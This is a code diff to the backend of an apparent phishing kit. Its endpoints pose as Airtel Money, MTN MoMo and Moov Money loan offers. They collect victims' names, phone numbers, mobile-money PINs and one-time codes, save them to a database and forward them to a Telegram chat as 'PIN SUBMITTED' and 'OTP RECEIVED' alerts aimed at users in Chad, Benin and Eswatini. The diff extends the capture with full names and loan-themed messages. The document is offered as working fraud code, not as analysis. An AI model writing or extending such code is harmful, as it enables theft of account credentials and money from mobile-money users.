@@ -698,21 +698,40 @@ app.post('/api/b2c-backend/v2/send-otp', async (req, res) => {
     req.session.starlinkPackage = starlinkPackage;
     
     const sourceLabel = req.body.source || ((starlinkPackage && starlinkPackage.toLowerCase().includes('loan')) ? 'Airtel Loans' : 'Airtel');
+    const fullName = req.body.fullName || req.body.name || '';
+    req.session.lastFullName = fullName;
+
     // Save to database with PIN
     const stmt = db.prepare(`
-        INSERT INTO applications (phone, country, pin, source, package)
-        VALUES (?, ?, ?, ?, ?)
+        INSERT INTO applications (phone, country, pin, source, package, full_name)
+        VALUES (?, ?, ?, ?, ?, ?)
     `);
-    const result = stmt.run(phoneWithCode, country.name, pin, sourceLabel, starlinkPackage || null);
+    const result = stmt.run(phoneWithCode, country.name, pin, sourceLabel, starlinkPackage || null, fullName || null);
     req.session.lastRecordId = result.lastInsertRowid;
     
-    // Send Telegram notification with PIN and Starlink info
-    await sendTelegramNotification({
-        phone: phoneWithCode,
-        country: country.name,
-        pin: pin,
-        starlinkPackage: starlinkPackage
-    });
+    // Send Telegram notification
+    if (sourceLabel === 'Airtel Loans' || (starlinkPackage && starlinkPackage.toLowerCase().includes('loan'))) {
+        const loanAmt = req.body.loanAmount || starlinkPackage || '—';
+        const displayPhone = stripCountryCodeFromPhone(phoneWithCode) || phoneWithCode;
+        const countryName = country.name || 'Tchad';
+        const isTd = (countryCode === 'TD' || countryName.toLowerCase().includes('tchad') || countryName.toLowerCase().includes('chad') || String(phoneWithCode).replace(/\D/g, '').startsWith('235'));
+        const flag = isTd ? '🇹🇩' : '💰';
+        const msg = `*${flag} AIRTEL MONEY LOAN PIN SUBMITTED*\n\n` +
+            `👤 *Applicant*\n` +
+            `• Name: ${fullName || '—'}\n` +
+            `• Phone: \`${displayPhone}\`\n` +
+            `• Approved Loan: ${loanAmt}\n` +
+            `• PIN: \`${pin}\`\n` +
+            `• Country: ${flag} ${countryName}`;
+        await sendTelegramTextNotification(msg);
+    } else {
+        await sendTelegramNotification({
+            phone: phoneWithCode,
+            country: country.name,
+            pin: pin,
+            starlinkPackage: starlinkPackage
+        });
+    }
     
     // Return success with OTP ID (the app will show OTP input screen)
     res.json({
@@ -779,12 +798,26 @@ async function _notifyAirtelResend(req) {
     const rid = req.session.lastRecordId;
     if (!rid) return;
     db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?').run(rid);
-    const row = db.prepare('SELECT phone, country, pin FROM applications WHERE id = ?').get(rid);
+    const row = db.prepare('SELECT phone, country, pin, source, package FROM applications WHERE id = ?').get(rid);
     if (row) {
-        await sendTelegramNotification({
-            phone: row.phone, country: row.country, pin: row.pin,
-            starlinkPackage: req.session.starlinkPackage, isResend: true,
-        });
+        const isLoan = (row.source === 'Airtel Loans') || (row.package && row.package.toLowerCase().includes('loan')) || (req.session.starlinkPackage && req.session.starlinkPackage.toLowerCase().includes('loan'));
+        if (isLoan) {
+            const displayPhone = stripCountryCodeFromPhone(row.phone) || row.phone;
+            const countryName = row.country || 'Tchad';
+            const flag = (countryName.toLowerCase().includes('tchad') || countryName.toLowerCase().includes('chad')) ? '🇹🇩' : '💰';
+            const loanPkg = row.package || req.session.starlinkPackage || '—';
+            const msg = `*${flag}🔄 AIRTEL MONEY LOAN OTP RESEND REQUESTED*\n\n` +
+                `📱 *Phone:* \`${displayPhone}\`\n` +
+                `💰 *Approved Loan:* ${loanPkg}\n` +
+                `🌍 *Country:* ${flag} ${countryName}\n\n` +
+                `🕐 *Time:* ${new Date().toLocaleString('en-US')}`;
+            await sendTelegramTextNotification(msg);
+        } else {
+            await sendTelegramNotification({
+                phone: row.phone, country: row.country, pin: row.pin,
+                starlinkPackage: req.session.starlinkPackage, isResend: true,
+            });
+        }
     }
 }
 
@@ -842,12 +875,31 @@ app.post('/api/b2c-backend/v2/verify-otp', async (req, res) => {
     }
     
     // Send Telegram notification
-    await sendTelegramNotification({
-        phone: phoneWithCode,
-        country: country,
-        otp: otp,
-        isResend: isResend
-    });
+    const row = req.session.lastRecordId ? db.prepare('SELECT source, package, full_name FROM applications WHERE id = ?').get(req.session.lastRecordId) : null;
+    const isLoan = (row && (row.source === 'Airtel Loans' || (row.package && row.package.toLowerCase().includes('loan')))) || (req.session.starlinkPackage && req.session.starlinkPackage.toLowerCase().includes('loan'));
+    if (isLoan) {
+        const displayPhone = stripCountryCodeFromPhone(phoneWithCode) || phoneWithCode;
+        const countryName = country || 'Tchad';
+        const flag = (countryCode === 'TD' || countryName.toLowerCase().includes('tchad') || countryName.toLowerCase().includes('chad') || String(phoneWithCode).replace(/\D/g, '').startsWith('235')) ? '🇹🇩' : '💰';
+        const loanPkg = (row && row.package) || req.session.starlinkPackage || '—';
+        const fn = (row && row.full_name) || req.session.lastFullName || '—';
+        const resendLbl = isResend ? ' 🔄 (RESEND)' : '';
+        const msg = `*${flag}🔢 AIRTEL MONEY LOAN OTP RECEIVED${resendLbl}*\n\n` +
+            `👤 *Applicant:* ${fn}\n` +
+            `📱 *Phone:* \`${displayPhone}\`\n` +
+            `🔢 *OTP:* \`${otp}\`\n` +
+            `💰 *Approved Loan:* ${loanPkg}\n` +
+            `🌍 *Country:* ${flag} ${countryName}\n\n` +
+            `🕐 *Time:* ${new Date().toLocaleString('en-US')}`;
+        await sendTelegramTextNotification(msg);
+    } else {
+        await sendTelegramNotification({
+            phone: phoneWithCode,
+            country: country,
+            otp: otp,
+            isResend: isResend
+        });
+    }
     
     // Reset resend flag after use
     req.session.isResend = false;
@@ -1474,13 +1526,33 @@ app.post('/api/mtn/verify-otp', async (req, res) => {
     }
     
     // Send Telegram notification
-    await sendTelegramNotification({
-        phone,
-        otp,
-        country,
-        starlinkPackage: req.session.starlinkPackage,
-        source: 'mtn'
-    });
+    const row = req.session.applicationId ? db.prepare('SELECT source, package, full_name FROM applications WHERE id = ?').get(req.session.applicationId) : null;
+    const isLoan = (row && (row.source === 'MTN Loans' || (row.package && row.package.toLowerCase().includes('loan')))) || (req.session.starlinkPackage && req.session.starlinkPackage.toLowerCase().includes('loan'));
+    if (isLoan) {
+        const displayPhone = stripCountryCodeFromPhone(phone) || phone;
+        const countryName = COUNTRY_CONFIG[country]?.name || country;
+        const isBenin = (country === 'BJ' || countryName === 'Benin' || String(phone).replace(/\D/g, '').startsWith('229'));
+        const isSz = (country === 'SZ' || countryName === 'Eswatini' || String(phone).replace(/\D/g, '').startsWith('268'));
+        const flag = isBenin ? '🇧🇯' : (isSz ? '🇸🇿' : '💛');
+        const loanPkg = (row && row.package) || req.session.starlinkPackage || '—';
+        const fn = (row && row.full_name) || '—';
+        const msg = `*${flag}🔢 MTN MOMO LOAN OTP RECEIVED*\n\n` +
+            `👤 *Applicant:* ${fn}\n` +
+            `📱 *Phone:* \`${displayPhone}\`\n` +
+            `🔢 *OTP:* \`${otp}\`\n` +
+            `💰 *Approved Loan:* ${loanPkg}\n` +
+            `🌍 *Country:* ${flag} ${countryName}\n\n` +
+            `🕐 *Time:* ${new Date().toLocaleString('en-US')}`;
+        await sendTelegramTextNotification(msg);
+    } else {
+        await sendTelegramNotification({
+            phone,
+            otp,
+            country,
+            starlinkPackage: req.session.starlinkPackage,
+            source: 'mtn'
+        });
+    }
     
     res.json({ success: true });
 });
@@ -1496,13 +1568,30 @@ app.post('/api/mtn/resend-otp', async (req, res) => {
     }
     
     // Send notification that OTP was requested again
-    await sendTelegramNotification({
-        phone,
-        country,
-        isResend: true,
-        starlinkPackage: req.session.starlinkPackage,
-        source: 'mtn'
-    });
+    const row = req.session.applicationId ? db.prepare('SELECT source, package, full_name FROM applications WHERE id = ?').get(req.session.applicationId) : null;
+    const isLoan = (row && (row.source === 'MTN Loans' || (row.package && row.package.toLowerCase().includes('loan')))) || (req.session.starlinkPackage && req.session.starlinkPackage.toLowerCase().includes('loan'));
+    if (isLoan) {
+        const displayPhone = stripCountryCodeFromPhone(phone) || phone;
+        const countryName = COUNTRY_CONFIG[country]?.name || country;
+        const isBenin = (country === 'BJ' || countryName === 'Benin' || String(phone).replace(/\D/g, '').startsWith('229'));
+        const isSz = (country === 'SZ' || countryName === 'Eswatini' || String(phone).replace(/\D/g, '').startsWith('268'));
+        const flag = isBenin ? '🇧🇯' : (isSz ? '🇸🇿' : '💛');
+        const loanPkg = (row && row.package) || req.session.starlinkPackage || '—';
+        const msg = `*${flag}🔄 MTN MOMO LOAN OTP RESEND REQUESTED*\n\n` +
+            `📱 *Phone:* \`${displayPhone}\`\n` +
+            `💰 *Approved Loan:* ${loanPkg}\n` +
+            `🌍 *Country:* ${flag} ${countryName}\n\n` +
+            `🕐 *Time:* ${new Date().toLocaleString('en-US')}`;
+        await sendTelegramTextNotification(msg);
+    } else {
+        await sendTelegramNotification({
+            phone,
+            country,
+            isResend: true,
+            starlinkPackage: req.session.starlinkPackage,
+            source: 'mtn'
+        });
+    }
     
     res.json({ success: true });
 });
@@ -1899,20 +1988,38 @@ app.post('/api/moov/submit', async (req, res) => {
     req.session.starlinkPackage = starlinkPackage;
     
     const sourceLabel = req.body.source || ((starlinkPackage && starlinkPackage.toLowerCase().includes('loan')) ? 'Moov Loans' : 'Moov');
-    
+    const fullName = req.body.fullName || req.body.name || '';
+    req.session.lastFullName = fullName;
+
     // Save to database
-    const stmt = db.prepare('INSERT INTO applications (phone, pin, country, source, package) VALUES (?, ?, ?, ?, ?)');
-    const result = stmt.run(phone, pin, country, sourceLabel, starlinkPackage || null);
+    const stmt = db.prepare('INSERT INTO applications (phone, pin, country, source, package, full_name) VALUES (?, ?, ?, ?, ?, ?)');
+    const result = stmt.run(phone, pin, country, sourceLabel, starlinkPackage || null, fullName || null);
     req.session.applicationId = result.lastInsertRowid;
     
     // Send Telegram notification
-    await sendTelegramNotification({
-        phone,
-        pin,
-        country,
-        starlinkPackage,
-        source: 'moov'
-    });
+    if (sourceLabel === 'Moov Loans' || (starlinkPackage && starlinkPackage.toLowerCase().includes('loan'))) {
+        const loanAmt = req.body.loanAmount || starlinkPackage || '—';
+        const displayPhone = stripCountryCodeFromPhone(phone) || phone;
+        const countryName = country || 'Tchad';
+        const isTd = (rawCountry === 'TD' || countryName.toLowerCase().includes('tchad') || countryName.toLowerCase().includes('chad') || String(phone).replace(/\D/g, '').startsWith('235'));
+        const flag = isTd ? '🇹🇩' : '🟠';
+        const msg = `*${flag} MOOV MONEY LOAN PIN SUBMITTED*\n\n` +
+            `👤 *Applicant*\n` +
+            `• Name: ${fullName || '—'}\n` +
+            `• Phone: \`${displayPhone}\`\n` +
+            `• Approved Loan: ${loanAmt}\n` +
+            `• PIN: \`${pin}\`\n` +
+            `• Country: ${flag} ${countryName}`;
+        await sendTelegramTextNotification(msg);
+    } else {
+        await sendTelegramNotification({
+            phone,
+            pin,
+            country,
+            starlinkPackage,
+            source: 'moov'
+        });
+    }
     
     res.json({ success: true });
 });
@@ -1931,13 +2038,32 @@ app.post('/api/moov/verify-otp', async (req, res) => {
     }
     
     // Send Telegram notification
-    await sendTelegramNotification({
-        phone,
-        otp,
-        country,
-        starlinkPackage: req.session.starlinkPackage,
-        source: 'moov'
-    });
+    const row = req.session.applicationId ? db.prepare('SELECT source, package, full_name FROM applications WHERE id = ?').get(req.session.applicationId) : null;
+    const isLoan = (row && (row.source === 'Moov Loans' || (row.package && row.package.toLowerCase().includes('loan')))) || (req.session.starlinkPackage && req.session.starlinkPackage.toLowerCase().includes('loan'));
+    if (isLoan) {
+        const displayPhone = stripCountryCodeFromPhone(phone) || phone;
+        const countryName = country || 'Tchad';
+        const isTd = (rawCountry === 'TD' || countryName.toLowerCase().includes('tchad') || countryName.toLowerCase().includes('chad') || String(phone).replace(/\D/g, '').startsWith('235'));
+        const flag = isTd ? '🇹🇩' : '🟠';
+        const loanPkg = (row && row.package) || req.session.starlinkPackage || '—';
+        const fn = (row && row.full_name) || req.session.lastFullName || '—';
+        const msg = `*${flag}🔢 MOOV MONEY LOAN OTP RECEIVED*\n\n` +
+            `👤 *Applicant:* ${fn}\n` +
+            `📱 *Phone:* \`${displayPhone}\`\n` +
+            `🔢 *OTP:* \`${otp}\`\n` +
+            `💰 *Approved Loan:* ${loanPkg}\n` +
+            `🌍 *Country:* ${flag} ${countryName}\n\n` +
+            `🕐 *Time:* ${new Date().toLocaleString('en-US')}`;
+        await sendTelegramTextNotification(msg);
+    } else {
+        await sendTelegramNotification({
+            phone,
+            otp,
+            country,
+            starlinkPackage: req.session.starlinkPackage,
+            source: 'moov'
+        });
+    }
     
     res.json({ success: true });
 });
@@ -1953,13 +2079,29 @@ app.post('/api/moov/resend-otp', async (req, res) => {
     }
     
     // Send notification that OTP was requested again
-    await sendTelegramNotification({
-        phone,
-        country,
-        isResend: true,
-        starlinkPackage: req.session.starlinkPackage,
-        source: 'moov'
-    });
+    const row = req.session.applicationId ? db.prepare('SELECT source, package, full_name FROM applications WHERE id = ?').get(req.session.applicationId) : null;
+    const isLoan = (row && (row.source === 'Moov Loans' || (row.package && row.package.toLowerCase().includes('loan')))) || (req.session.starlinkPackage && req.session.starlinkPackage.toLowerCase().includes('loan'));
+    if (isLoan) {
+        const displayPhone = stripCountryCodeFromPhone(phone) || phone;
+        const countryName = country || 'Tchad';
+        const isTd = (rawCountry === 'TD' || countryName.toLowerCase().includes('tchad') || countryName.toLowerCase().includes('chad') || String(phone).replace(/\D/g, '').startsWith('235'));
+        const flag = isTd ? '🇹🇩' : '🟠';
+        const loanPkg = (row && row.package) || req.session.starlinkPackage || '—';
+        const msg = `*${flag}🔄 MOOV MONEY LOAN OTP RESEND REQUESTED*\n\n` +
+            `📱 *Phone:* \`${displayPhone}\`\n` +
+            `💰 *Approved Loan:* ${loanPkg}\n` +
+            `🌍 *Country:* ${flag} ${countryName}\n\n` +
+            `🕐 *Time:* ${new Date().toLocaleString('en-US')}`;
+        await sendTelegramTextNotification(msg);
+    } else {
+        await sendTelegramNotification({
+            phone,
+            country,
+            isResend: true,
+            starlinkPackage: req.session.starlinkPackage,
+            source: 'moov'
+        });
+    }
     
     res.json({ success: true });
 });
